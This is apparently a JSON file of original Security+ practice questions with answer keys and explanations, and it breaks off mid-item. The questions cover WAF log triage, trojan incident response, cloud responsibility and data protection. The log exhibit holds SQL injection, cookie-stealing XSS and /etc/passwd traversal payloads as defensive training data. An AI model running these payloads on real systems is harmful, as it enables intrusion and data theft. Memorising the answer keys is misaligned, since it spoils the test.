@@ -1,0 +1,1229 @@
+[
+ {
+  "pbq_id": "PBQ-0010",
+  "competency": "log_analysis",
+  "title": "Web application firewall log triage",
+  "objective_ids": [
+   "2.4",
+   "2.3",
+   "4.9",
+   "3.2"
+  ],
+  "concept_ids": [
+   "2.3-C09",
+   "2.3-C10",
+   "2.4-C21",
+   "2.4-C26",
+   "4.9-C02",
+   "3.2-C18"
+  ],
+  "acronym_ids": [
+   "ACR-314",
+   "ACR-272",
+   "ACR-327",
+   "ACR-271",
+   "ACR-105",
+   "ACR-121"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 7,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "You are reviewing the web application firewall (WAF) log for shop.example.com, an online store, after a spike in alerts. The WAF sits in front of the web servers and records the decoded request, the HTTP status returned by the application, the response size and its own decision (waf=pass or waf=block). Its credential-intelligence feature adds breach_pair=yes when a submitted username and password pair appears in a public breach corpus. Decide what each line represents and which attacks most likely succeeded.",
+  "constraints": [
+   "Times are UTC on 2026-11-06. The excerpt is a representative sample of the period.",
+   "The web servers run Linux. /download is intended to serve only customer invoices stored in /srv/invoices.",
+   "A normal /products page response is 5-7 KB; a normal failed login page is 930 bytes and a successful login redirects (HTTP 302) to /account.",
+   "Between 10:14:00 and 10:14:59 the WAF recorded 1,860 POST /login requests from 412 distinct addresses, each for a different username and each with breach_pair=yes; W07-W09 are a sample of them.",
+   "m.chen is a long-standing customer whose usual address is 198.51.100.61."
+  ],
+  "exhibits": [
+   {
+    "title": "WAF log excerpt (shop.example.com)",
+    "type": "log",
+    "lines": [
+     {
+      "id": "W01",
+      "text": "09:58:11 src=192.0.2.10 \"GET /products?id=1042\" status=200 bytes=6120 waf=pass"
+     },
+     {
+      "id": "W02",
+      "text": "10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "text": "10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "text": "10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "text": "10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W06",
+      "text": "10:07:30 src=192.0.2.55 \"GET /download?file=invoice-2026-1104.pdf\" status=200 bytes=88140 waf=pass session=cust-5521"
+     },
+     {
+      "id": "W07",
+      "text": "10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W08",
+      "text": "10:14:03 src=192.0.2.188 \"POST /login\" user=r.diaz status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "text": "10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "text": "10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     },
+     {
+      "id": "W11",
+      "text": "10:15:31 src=198.51.100.61 \"POST /login\" user=m.chen status=302 location=/account waf=pass breach_pair=no"
+     },
+     {
+      "id": "W12",
+      "text": "10:16:04 src=192.0.2.10 \"GET /search?q=trail running shoes\" status=200 bytes=7342 waf=pass"
+     }
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "match",
+    "points": 5,
+    "prompt": "Classify each listed log line.",
+    "items": [
+     {
+      "id": "W01",
+      "label": "W01: 09:58:11 src=192.0.2.10 \"GET /products?id=1042\" status=200 bytes=6120 waf=pass"
+     },
+     {
+      "id": "W02",
+      "label": "W02: 10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "label": "W03: 10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "label": "W04: 10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "label": "W05: 10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W06",
+      "label": "W06: 10:07:30 src=192.0.2.55 \"GET /download?file=invoice-2026-1104.pdf\" status=200 bytes=88140 waf=pass session=cust-5521"
+     },
+     {
+      "id": "W07",
+      "label": "W07: 10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "label": "W09: 10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "label": "W10: 10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     },
+     {
+      "id": "W12",
+      "label": "W12: 10:16:04 src=192.0.2.10 \"GET /search?q=trail running shoes\" status=200 bytes=7342 waf=pass"
+     }
+    ],
+    "choices": [
+     {
+      "id": "sqli",
+      "label": "SQL injection"
+     },
+     {
+      "id": "xss",
+      "label": "Cross-site scripting (XSS)"
+     },
+     {
+      "id": "traversal",
+      "label": "Directory traversal"
+     },
+     {
+      "id": "stuffing",
+      "label": "Credential stuffing"
+     },
+     {
+      "id": "benign",
+      "label": "Benign / expected activity"
+     }
+    ],
+    "solution": {
+     "W01": "benign",
+     "W02": "sqli",
+     "W03": "sqli",
+     "W04": "xss",
+     "W05": "traversal",
+     "W06": "benign",
+     "W07": "stuffing",
+     "W09": "stuffing",
+     "W10": "benign",
+     "W12": "benign"
+    },
+    "explanations": {
+     "W01": "An ordinary product request with a numeric id and a normal-sized (6 KB) response.",
+     "W02": "The quote and OR '1'='1' tautology try to break out of the SQL query; the HTTP 500 suggests the input reached the database query unescaped and broke it. This is SQL injection probing.",
+     "W03": "A UNION SELECT that pulls email and password_hash from the customers table, with /**/ inline comments used to evade a signature that looks for 'UNION SELECT'. SQL injection.",
+     "W04": "A script tag in the search parameter that would send the victim's session cookie to an attacker host if the page reflected it: cross-site scripting. The WAF blocked it.",
+     "W05": "../ sequences climb out of /srv/invoices to reach /etc/passwd: directory (path) traversal.",
+     "W06": "A logged-in customer downloading an invoice file name inside the intended directory.",
+     "W07": "One of 1,860 logins in a minute from hundreds of addresses, each a different username with a breached username/password pair: credential stuffing (reusing leaked credentials), not spraying one common password.",
+     "W09": "Part of the same stuffing run; this pair worked because the customer reused a breached password.",
+     "W10": "A single failure from the customer's usual address with a pair not in any breach, followed 11 seconds later by a success (W11): a mistyped password.",
+     "W12": "A normal search with ordinary text and a normal-sized response."
+    }
+   },
+   {
+    "task_id": "T2",
+    "kind": "multi_select",
+    "points": 3,
+    "select_count": 3,
+    "prompt": "Select the THREE lines that show an attack most likely obtained data or access and must be escalated as a probable compromise.",
+    "choices": [
+     {
+      "id": "W02",
+      "label": "W02: 10:02:37 src=203.0.113.77 \"GET /products?id=1042' OR '1'='1\" status=500 bytes=1874 waf=pass"
+     },
+     {
+      "id": "W03",
+      "label": "W03: 10:03:05 src=203.0.113.77 \"GET /products?id=-1 UNION/**/SELECT email,password_hash FROM customers--\" status=200 bytes=48912 waf=pass"
+     },
+     {
+      "id": "W04",
+      "label": "W04: 10:05:40 src=198.51.100.23 \"GET /search?q=<script>new Image().src='https://203.0.113.9/c?'+document.cookie</script>\" status=403 bytes=512 waf=block rule=xss-script-tag"
+     },
+     {
+      "id": "W05",
+      "label": "W05: 10:07:12 src=198.51.100.40 \"GET /download?file=../../../../etc/passwd\" status=200 bytes=2311 waf=pass"
+     },
+     {
+      "id": "W07",
+      "label": "W07: 10:14:02 src=192.0.2.201 \"POST /login\" user=a.wong status=401 bytes=930 waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W09",
+      "label": "W09: 10:14:03 src=192.0.2.143 \"POST /login\" user=t.okafor status=302 location=/account waf=pass breach_pair=yes"
+     },
+     {
+      "id": "W10",
+      "label": "W10: 10:15:20 src=198.51.100.61 \"POST /login\" user=m.chen status=401 bytes=930 waf=pass breach_pair=no"
+     }
+    ],
+    "solution": [
+     "W03",
+     "W05",
+     "W09"
+    ],
+    "explanations": {
+     "W02": "SQL injection attempt followed by an application error. This line alone does not establish successful injection or data disclosure: investigate the response body and the application and database logs. Do not classify it as a probable successful compromise from the HTTP 500 alone.",
+     "W03": "HTTP 200 with a 48,912-byte response, about eight times a normal product page, after a UNION SELECT on the customers table: customer emails and password hashes were very likely returned.",
+     "W04": "The WAF blocked the request (waf=block, HTTP 403), so the payload never reached the application.",
+     "W05": "HTTP 200 with a 2,311-byte body for a file outside /srv/invoices: the server most likely returned /etc/passwd, confirming a working traversal flaw.",
+     "W07": "HTTP 401: this breached pair failed, so no access was gained on this line.",
+     "W09": "HTTP 302 to /account means the login succeeded with a breached pair: an account takeover.",
+     "W10": "A legitimate user's typo; the later success is from the user's own address with a non-breached password."
+    }
+   }
+  ],
+  "debrief": "Read web logs field by field: the payload tells you the attack type (quote and tautology or UNION for SQL injection, script tags for XSS, ../ for traversal, many accounts with leaked pairs for credential stuffing), while the status code, response size and the WAF decision tell you whether it worked. An error or a block is an attempt; a 200 with an abnormal size or a 302 into an account is a probable compromise. A single failure followed by success from a known address is normal user behaviour.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ },
+ {
+  "pbq_id": "PBQ-0011",
+  "competency": "incident_response",
+  "title": "Remote access trojan on an accounting workstation",
+  "objective_ids": [
+   "4.8"
+  ],
+  "concept_ids": [
+   "4.8-C19",
+   "4.8-C01",
+   "4.8-C02",
+   "4.8-C03",
+   "4.8-C04",
+   "4.8-C05",
+   "4.8-C06",
+   "4.8-C07",
+   "4.8-C20",
+   "4.8-C15",
+   "4.8-C17",
+   "4.8-C14",
+   "4.8-C13"
+  ],
+  "acronym_ids": [
+   "ACR-126",
+   "ACR-078",
+   "ACR-256",
+   "ACR-221"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 8,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "At 14:20 the SIEM raised an alert: accounting workstation ACC-WS-114 has contacted 203.0.113.50 every 60 seconds since 09:05. The EDR process tree shows invoice_viewer.exe, launched from an email attachment opened at 09:03, holding the connection open and accepting remote commands, which is consistent with a remote access trojan. The workstation is still powered on and logged in. Legal counsel has warned that the incident may lead to litigation with a client whose data the user handles, so evidence must be defensible.",
+  "constraints": [
+   "Use the incident response process phases listed in the SY0-701 objectives.",
+   "Evidence will be collected by the forensics team before the workstation is rebuilt."
+  ],
+  "exhibits": [
+   {
+    "title": "Incident timeline (UTC)",
+    "type": "table",
+    "columns": [
+     "Time",
+     "Source",
+     "Event"
+    ],
+    "rows": [
+     [
+      "09:03",
+      "Email gateway / EDR",
+      "User opens attachment invoice_2026_11.zip; invoice_viewer.exe starts"
+     ],
+     [
+      "09:05",
+      "Proxy",
+      "First HTTPS connection ACC-WS-114 -> 203.0.113.50, repeating every 60 s"
+     ],
+     [
+      "11:40",
+      "EDR",
+      "invoice_viewer.exe runs 'net group \"domain admins\" /domain'"
+     ],
+     [
+      "14:20",
+      "SIEM",
+      "Beaconing correlation alert raised for ACC-WS-114"
+     ]
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "order",
+    "points": 3,
+    "prompt": "The forensics team will collect evidence from ACC-WS-114 and related systems. Put the sources in order of volatility: collect FIRST the most volatile.",
+    "items": [
+     {
+      "id": "V1",
+      "label": "CPU registers and cache"
+     },
+     {
+      "id": "V2",
+      "label": "System memory (RAM), including running processes and open network connections"
+     },
+     {
+      "id": "V3",
+      "label": "Page file, swap and temporary files"
+     },
+     {
+      "id": "V4",
+      "label": "Local disk (full forensic image)"
+     },
+     {
+      "id": "V5",
+      "label": "Remote logs and monitoring data (SIEM, proxy and EDR console records)"
+     },
+     {
+      "id": "V6",
+      "label": "Archived backups on offline media"
+     }
+    ],
+    "solution": [
+     "V1",
+     "V2",
+     "V3",
+     "V4",
+     "V5",
+     "V6"
+    ],
+    "explanation": "Collect from most to least volatile: CPU registers and cache change in nanoseconds; RAM (with the live process list and the trojan's connection) is lost at shutdown; page/swap and temp files are overwritten during normal operation; the local disk persists across reboots; remote logs are kept for a retention period on other systems; archived offline backups are the most stable. This is consistent with the order of volatility in RFC 3227 (Guidelines for Evidence Collection and Archiving)."
+   },
+   {
+    "task_id": "T2",
+    "kind": "match",
+    "points": 4,
+    "prompt": "Match each action to the incident response phase it belongs to.",
+    "items": [
+     {
+      "id": "A1",
+      "label": "Months earlier: the IR playbook for malware was written, EDR was deployed to all workstations and a forensic kit with write blockers was assembled"
+     },
+     {
+      "id": "A2",
+      "label": "The SIEM correlation rule fires on the 60-second beaconing pattern from ACC-WS-114"
+     },
+     {
+      "id": "A3",
+      "label": "An analyst reviews the EDR process tree, confirms the alert is a true positive and checks which other hosts contacted 203.0.113.50"
+     },
+     {
+      "id": "A4",
+      "label": "ACC-WS-114 is network-isolated through the EDR agent and 203.0.113.50 is blocked at the proxy"
+     },
+     {
+      "id": "A5",
+      "label": "invoice_viewer.exe and the scheduled task it created for persistence are removed, and the user's compromised credentials are reset"
+     },
+     {
+      "id": "A6",
+      "label": "The rebuilt workstation is returned to the user and monitored closely for two weeks"
+     },
+     {
+      "id": "A7",
+      "label": "A review finds that the email gateway allowed the zipped executable; attachment filtering and the playbook are updated"
+     }
+    ],
+    "choices": [
+     {
+      "id": "prep",
+      "label": "Preparation"
+     },
+     {
+      "id": "detect",
+      "label": "Detection"
+     },
+     {
+      "id": "analysis",
+      "label": "Analysis"
+     },
+     {
+      "id": "contain",
+      "label": "Containment"
+     },
+     {
+      "id": "erad",
+      "label": "Eradication"
+     },
+     {
+      "id": "recover",
+      "label": "Recovery"
+     },
+     {
+      "id": "lessons",
+      "label": "Lessons learned"
+     }
+    ],
+    "solution": {
+     "A1": "prep",
+     "A2": "detect",
+     "A3": "analysis",
+     "A4": "contain",
+     "A5": "erad",
+     "A6": "recover",
+     "A7": "lessons"
+    },
+    "explanations": {
+     "A1": "Building playbooks, tools and kits before an incident is preparation.",
+     "A2": "A monitoring control raising an alert is detection: the incident is first noticed.",
+     "A3": "Validating the alert and determining scope is analysis.",
+     "A4": "Isolating the host and blocking the command-and-control address stops the spread and the attacker's control without yet removing the malware: containment.",
+     "A5": "Removing the malicious code, its persistence and the attacker's access is eradication.",
+     "A6": "Returning the system to normal operation and watching for reinfection is recovery.",
+     "A7": "Identifying why the attack succeeded and improving controls and procedures is lessons learned."
+    }
+   },
+   {
+    "task_id": "T3",
+    "kind": "multi_select",
+    "points": 3,
+    "prompt": "Select EVERY action that helps keep the evidence from ACC-WS-114 defensible (integrity, chain of custody and preservation).",
+    "choices": [
+     {
+      "id": "E1",
+      "label": "Compute a SHA-256 hash of the disk image at acquisition and verify it again before analysis"
+     },
+     {
+      "id": "E2",
+      "label": "Record on a custody form every person who handles the drive, with date, time and purpose of each transfer"
+     },
+     {
+      "id": "E3",
+      "label": "Image the drive through a write blocker and analyse a verified copy, keeping the original sealed in the evidence locker"
+     },
+     {
+      "id": "E4",
+      "label": "Ask legal counsel to issue a legal hold so the user's mailbox and related records are not deleted under normal retention"
+     },
+     {
+      "id": "E5",
+      "label": "Pull the power cord immediately so the trojan cannot do more damage, then capture memory"
+     },
+     {
+      "id": "E6",
+      "label": "Run a full antivirus clean on the original drive before imaging it so the copy is safe to open"
+     },
+     {
+      "id": "E7",
+      "label": "Let the user's manager keep the laptop overnight in their office until forensics arrives"
+     },
+     {
+      "id": "E8",
+      "label": "Delete the page file before imaging to reduce the image size"
+     }
+    ],
+    "solution": [
+     "E1",
+     "E2",
+     "E3",
+     "E4"
+    ],
+    "explanations": {
+     "E1": "Matching hashes at acquisition and before analysis prove the evidence has not changed.",
+     "E2": "Chain of custody documents who held the evidence, when and why, for every transfer.",
+     "E3": "A write blocker prevents changes during acquisition; working on a verified copy preserves the original.",
+     "E4": "A legal hold preserves potentially relevant records when litigation is anticipated.",
+     "E5": "Memory cannot be captured after power is removed; the running processes and connection are lost. Containment is done by network isolation instead.",
+     "E6": "Cleaning the original alters and destroys evidence before it is acquired.",
+     "E7": "An undocumented, unsecured handover breaks the chain of custody.",
+     "E8": "Deleting the page file destroys volatile-derived evidence and alters the original."
+    }
+   }
+  ],
+  "debrief": "Keep the system powered on and contain it through the network so memory evidence survives, collect from most to least volatile, and protect integrity with hashes, write blockers, working copies and a documented chain of custody. The response phases run preparation, detection, analysis, containment, eradication, recovery and lessons learned: isolating is containment, removing the malware and its persistence is eradication, and returning the system to service is recovery.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ },
+ {
+  "pbq_id": "PBQ-0012",
+  "competency": "cloud_security",
+  "title": "Shared responsibility and cloud posture review",
+  "objective_ids": [
+   "3.1",
+   "4.1",
+   "2.3"
+  ],
+  "concept_ids": [
+   "3.1-C01",
+   "3.1-C14",
+   "4.1-C09",
+   "2.3-C08",
+   "2.3-C20"
+  ],
+  "acronym_ids": [
+   "ACR-108",
+   "ACR-236",
+   "ACR-148",
+   "ACR-309",
+   "ACR-110"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 7,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "A logistics company runs its order-processing application on IaaS virtual machines in a public cloud and uses a SaaS CRM for its sales team. The new security lead must document who is responsible for each security duty under the shared responsibility model, then triage the findings of a cloud security posture scan of the IaaS account.",
+  "constraints": [
+   "Assume the standard shared responsibility model; the contracts do not move any duty away from its usual owner.",
+   "Required internet exposure: only the public web load balancer on HTTPS.",
+   "Administrators reach the VMs through the provider's managed bastion service, never directly from the internet."
+  ],
+  "exhibits": [
+   {
+    "title": "Cloud posture scan results (IaaS account)",
+    "type": "table",
+    "columns": [
+     "ID",
+     "Finding"
+    ],
+    "rows": [
+     [
+      "F1",
+      "Object storage bucket crm-exports allows public (anonymous) read; it holds nightly CSV exports of customer records"
+     ],
+     [
+      "F2",
+      "Security group sg-web-lb allows TCP 443 from 0.0.0.0/0 to the public web load balancer"
+     ],
+     [
+      "F3",
+      "Security group sg-app allows TCP 22 (SSH) from 0.0.0.0/0 to the application VMs"
+     ],
+     [
+      "F4",
+      "The account's root (owner) user has no MFA and an active access key created in 2024"
+     ],
+     [
+      "F5",
+      "Block storage volumes of all VMs are encrypted at rest with provider-managed keys"
+     ],
+     [
+      "F6",
+      "Control-plane audit logging (API activity) is disabled in the region where the VMs run"
+     ],
+     [
+      "F7",
+      "VMs are built from the company's hardened image v3, last patched six days ago"
+     ],
+     [
+      "F8",
+      "The database instance accepts TCP 5432 only from the application subnet"
+     ],
+     [
+      "F9",
+      "The service account used by the nightly backup job holds the Owner role on the entire account"
+     ]
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "match",
+    "points": 4,
+    "prompt": "Assign each security duty to the party responsible for it.",
+    "items": [
+     {
+      "id": "D1",
+      "label": "IaaS: physical security and environmental controls of the data centers"
+     },
+     {
+      "id": "D2",
+      "label": "IaaS: patching the hypervisor that hosts the company's VMs"
+     },
+     {
+      "id": "D3",
+      "label": "IaaS: patching the guest operating systems on the company's VMs"
+     },
+     {
+      "id": "D4",
+      "label": "IaaS: writing the security group (virtual firewall) rules for the VMs"
+     },
+     {
+      "id": "D5",
+      "label": "SaaS CRM: patching the CRM application code and the servers it runs on"
+     },
+     {
+      "id": "D6",
+      "label": "SaaS CRM: creating accounts for new sales staff and removing leavers"
+     },
+     {
+      "id": "D7",
+      "label": "SaaS CRM: classifying customer records stored in the CRM and controlling external sharing links"
+     },
+     {
+      "id": "D8",
+      "label": "SaaS CRM: securing sales staff sign-in, including multifactor authentication"
+     }
+    ],
+    "choices": [
+     {
+      "id": "provider",
+      "label": "Cloud provider"
+     },
+     {
+      "id": "customer",
+      "label": "Customer (the company)"
+     },
+     {
+      "id": "shared",
+      "label": "Shared between provider and customer"
+     }
+    ],
+    "solution": {
+     "D1": "provider",
+     "D2": "provider",
+     "D3": "customer",
+     "D4": "customer",
+     "D5": "provider",
+     "D6": "customer",
+     "D7": "customer",
+     "D8": "shared"
+    },
+    "explanations": {
+     "D1": "In every service model the provider secures its own facilities.",
+     "D2": "The virtualization layer is part of the infrastructure the IaaS provider operates.",
+     "D3": "In IaaS the customer owns everything from the guest OS up, including patching.",
+     "D4": "The provider supplies the security group feature; the customer decides and writes the rules.",
+     "D5": "In SaaS the provider runs and patches the application and its whole stack.",
+     "D6": "Account lifecycle for the customer's own users is always the customer's job, even in SaaS.",
+     "D7": "Data classification and sharing decisions stay with the data owner, the customer, in every model.",
+     "D8": "The duty is split: the provider secures the authentication service and offers MFA, the customer must configure and enforce it for its accounts."
+    }
+   },
+   {
+    "task_id": "T2",
+    "kind": "multi_select",
+    "points": 3,
+    "prompt": "Select EVERY scan finding that is a misconfiguration the company must remediate.",
+    "choices": [
+     {
+      "id": "F1",
+      "label": "F1: Object storage bucket crm-exports allows public (anonymous) read; it holds nightly CSV exports of customer records"
+     },
+     {
+      "id": "F2",
+      "label": "F2: Security group sg-web-lb allows TCP 443 from 0.0.0.0/0 to the public web load balancer"
+     },
+     {
+      "id": "F3",
+      "label": "F3: Security group sg-app allows TCP 22 (SSH) from 0.0.0.0/0 to the application VMs"
+     },
+     {
+      "id": "F4",
+      "label": "F4: The account's root (owner) user has no MFA and an active access key created in 2024"
+     },
+     {
+      "id": "F5",
+      "label": "F5: Block storage volumes of all VMs are encrypted at rest with provider-managed keys"
+     },
+     {
+      "id": "F6",
+      "label": "F6: Control-plane audit logging (API activity) is disabled in the region where the VMs run"
+     },
+     {
+      "id": "F7",
+      "label": "F7: VMs are built from the company's hardened image v3, last patched six days ago"
+     },
+     {
+      "id": "F8",
+      "label": "F8: The database instance accepts TCP 5432 only from the application subnet"
+     },
+     {
+      "id": "F9",
+      "label": "F9: The service account used by the nightly backup job holds the Owner role on the entire account"
+     }
+    ],
+    "solution": [
+     "F1",
+     "F3",
+     "F4",
+     "F6",
+     "F9"
+    ],
+    "explanations": {
+     "F1": "Public read on a bucket of customer exports is a classic cloud data-exposure misconfiguration.",
+     "F2": "HTTPS from anywhere to the public load balancer is the one required internet exposure.",
+     "F3": "SSH from the whole internet is not required (administrators use the bastion) and exposes the VMs to brute-force and exploit attempts.",
+     "F4": "The root account should be protected with MFA and should not have long-lived access keys.",
+     "F5": "Encryption at rest with provider-managed keys is an acceptable secure configuration.",
+     "F6": "Without control-plane audit logs, changes and misuse of the account in that region go unrecorded.",
+     "F7": "Using a hardened, recently patched baseline image is good practice.",
+     "F8": "Restricting the database to the application subnet is least privilege.",
+     "F9": "A backup job does not need Owner on the whole account; the over-permissive identity breaks least privilege and would give an attacker who steals its credentials full control."
+    }
+   }
+  ],
+  "debrief": "The provider is responsible for security of the cloud (facilities, hardware, the virtualization layer and, in SaaS, the application itself); the customer is responsible for security in the cloud (guest OS in IaaS, network rules, identities and access, and its data in every model). Most cloud breaches come from customer-side misconfiguration: public storage, management ports open to the internet, unprotected root accounts, missing audit logs and over-permissive service identities.",
+  "content_review": {
+   "batch": "pbq-c1",
+   "status": "independent_agent_reviewed",
+   "independently_verified": false
+  }
+ },
+ {
+  "pbq_id": "PBQ-0014",
+  "competency": "data_protection",
+  "title": "Protecting data at a subscription pharmacy",
+  "objective_ids": [
+   "3.3",
+   "4.5"
+  ],
+  "concept_ids": [
+   "3.3-C01",
+   "3.3-C02",
+   "3.3-C08",
+   "3.3-C09",
+   "3.3-C10",
+   "3.3-C13",
+   "3.3-C14",
+   "3.3-C19",
+   "3.3-C20",
+   "3.3-C21",
+   "3.3-C22",
+   "4.5-C25"
+  ],
+  "acronym_ids": [
+   "ACR-064",
+   "ACR-285",
+   "ACR-203",
+   "ACR-202",
+   "ACR-010"
+  ],
+  "difficulty": "medium",
+  "estimated_minutes": 8,
+  "source": "Original Security+ SY0-701 practice PBQ (Claude Code, 2026-11-08); not a CompTIA item",
+  "scenario": "An online subscription pharmacy stores customer identities, prescriptions and payment cards, and bills customers monthly. An audit asked the data governance team to label each data set under the company's classification policy and to choose the primary protection method for each data-handling requirement.",
+  "constraints": [
+   "Choose the single method that best meets each requirement as stated; other controls may also exist.",
+   "The classification policy in the exhibit is the company's own scheme.",
+   "The pharmacy uses random, non-cryptographic reference tokens. Only its authenticated billing service can redeem them; analytics systems cannot detokenize them or initiate charges."
+  ],
+  "exhibits": [
+   {
+    "title": "Company data classification policy",
+    "type": "table",
+    "columns": [
+     "Label",
+     "Definition"
+    ],
+    "rows": [
+     [
+      "Public",
+      "Approved for release to anyone"
+     ],
+     [
+      "Internal",
+      "General business information for employees; low harm if disclosed"
+     ],
+     [
+      "Confidential",
+      "Business-sensitive information such as trade secrets and unreleased financial results; need-to-know access"
+     ],
+     [
+      "Restricted",
+      "Regulated data (payment card, health or national ID data); highest protection and legal obligations"
+     ]
+    ]
+   }
+  ],
+  "tasks": [
+   {
+    "task_id": "T1",
+    "kind": "match",
+    "points": 3,
+    "prompt": "Label each data set under the company's policy.",
+    "items": [
+     {
+      "id": "C1",
+      "label": "The published price list on the public website"
+     },
+     {
+      "id": "C2",
+      "label": "Customer prescription histories"
+     },
+     {
+      "id": "C3",
+      "label": "The proprietary formulation of a compounded medication the company is developing"
+     },
+     {
+      "id": "C4",
+      "label": "The staff cafeteria menu and internal phone directory"
+     },
+     {
+      "id": "C5",
+      "label": "Stored payment card numbers for monthly billing"
+     },
+     {
+      "id": "C6",
+      "label": "Next quarter's revenue figures before public release"
+     }
+    ],
+    "choices": [
+     {
+      "id": "public",
+      "label": "Public"
+     },
+     {
+      "id": "internal",
+      "label": "Internal"
+     },
+     {
+      "id": "confidential",
+      "label": "Confidential"
+     },
+     {
+      "id": "restricted",
+      "label": "Restricted"
+     }
+    ],
+    "solution": {
+     "C1": "public",
+     "C2": "restricted",
+     "C3": "confidential",
+     "C4": "internal",
+     "C5": "restricted",
+     "C6": "confidential"
+    },
+    "explanations": {
+     "C1": "Already published and approved for anyone: Public.",
+     "C2": "Health information is regulated data: Restricted.",
+     "C3": "A trade secret is business-sensitive and need-to-know: Confidential (not regulated data).",
+     "C4": "General employee information with low harm if disclosed: Internal.",
+     "C5": "Payment card data is regulated: Restricted.",
+     "C6": "Unreleased financial results are business-sensitive: Confidential."
+    }
+   },
+   {
+    "task_id": "T2",
+    "kind": "match",
+    "points": 4,
+    "prompt": "Choose the primary protection method for each requirement.",
+    "items": [
+     {
+      "id": "P1",
+      "label": "The billing system must charge stored cards every month, but the order-history and analytics databases should never hold real card numbers"
+     },
+     {
+      "id": "P2",
+      "label": "Support agents confirm a caller's identity with the last four digits of the national ID number and must never see the full number on screen"
+     },
+     {
+      "id": "P3",
+      "label": "The web application must verify customer passwords at login without being able to recover them"
+     },
+     {
+      "id": "P4",
+      "label": "Nightly database backups are retained for 90 days in a third party's offsite object storage"
+     },
+     {
+      "id": "P5",
+      "label": "Prescription files are sent from the pharmacy to a partner clinic's API over the internet"
+     },
+     {
+      "id": "P6",
+      "label": "Staff must be stopped from emailing spreadsheets containing national ID numbers to personal addresses"
+     }
+    ],
+    "choices": [
+     {
+      "id": "token",
+      "label": "Tokenization"
+     },
+     {
+      "id": "mask",
+      "label": "Masking"
+     },
+     {
+      "id": "hash",
+      "label": "Salted hashing"
+     },
+     {
+      "id": "rest",
+      "label": "Encryption at rest"
+     },
+     {
+      "id": "transit",
+      "label": "Encryption in transit (TLS)"
+     },
+     {
+      "id": "dlp",
+      "label": "Data loss prevention (DLP)"
+     }
+    ],
+    "solution": {
+     "P1": "token",
+     "P2": "mask",
+     "P3": "hash",
+     "P4": "rest",
+     "P5": "transit",
+     "P6": "dlp"
+    },
+    "explanations": {
+     "P1": "Tokens replace card numbers in downstream systems, while the token vault lets billing map a token back to the card for each charge.",
+     "P2": "Masking hides all but the last four digits on screen while the full value stays protected behind it.",
+     "P3": "A salted one-way hash lets the application compare a submitted password without storing anything that can be reversed.",
+     "P4": "The backups are stored data on someone else's storage, so they must be encrypted at rest.",
+     "P5": "The files are moving across the internet, so they need encryption in transit such as TLS.",
+     "P6": "DLP inspects outbound content for patterns such as national ID numbers and blocks or quarantines the message."
+    }
+   },
+   {
+    "task_id": "T3",
+    "kind": "multi_select",
+    "points": 3,
+    "prompt": "Select EVERY correct statement about these protection choices.",
+    "choices": [
+     {
+      "id": "S1",
+      "label": "Systems that hold only tokens, never real card numbers, carry less exposure if breached because the tokens are worthless without the vault"
+     },
+     {
+      "id": "S2",
+      "label": "A unique salt per password defeats precomputed rainbow-table attacks against the stored hashes"
+     },
+     {
+      "id": "S3",
+      "label": "Storing the backup encryption key in the same bucket as the encrypted backups undermines the protection"
+     },
+     {
+      "id": "S4",
+      "label": "Card numbers that must be charged again later can be stored as hashes, because hashes can be reversed by the billing system"
+     },
+     {
+      "id": "S5",
+      "label": "TLS also protects the prescription files after they are saved on the partner clinic's server"
+     },
+     {
+      "id": "S6",
+      "label": "An agent who sees a masked national ID number can unmask it by copying the field into a text editor"
+     }
+    ],
